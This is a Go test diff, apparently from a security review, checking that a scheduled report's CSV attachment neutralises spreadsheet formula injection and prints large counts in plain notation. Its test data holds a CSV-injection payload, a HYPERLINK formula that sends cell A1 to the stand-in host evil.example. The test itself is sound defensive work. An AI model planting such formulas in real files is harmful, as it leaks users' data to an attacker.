@@ -13,8 +13,8 @@ import (
 type titleRunner struct{}
 
 func (titleRunner) Run(context.Context, semantic.Scope, semantic.Query) (*semantic.Result, error) {
-	return &semantic.Result{Rows: [][]any{{`=HYPERLINK("http://evil.example/?"&A1,"click")`, uint64(5)}},
-		Totals: map[string]any{"pageviews": uint64(5)}}, nil
+	return &semantic.Result{Rows: [][]any{{`=HYPERLINK("http://evil.example/?"&A1,"click")`, float64(1234567)}},
+		Totals: map[string]any{"pageviews": float64(1234567)}}, nil
 }
 
 // Review proof: a tracked page title reaches the scheduled report's CSV attachment as a live formula.
@@ -32,5 +32,8 @@ func TestReviewReportCSVFormula(t *testing.T) {
 	t.Logf("attachment:\n%s", csv)
 	if strings.Contains(csv, "\n\"=HYPERLINK") {
 		t.Errorf("VULNERABLE: formula cell not neutralised in report CSV attachment")
+	}
+	if !strings.Contains(csv, ",1234567\n") {
+		t.Errorf("large count not in plain notation")
 	}
 }
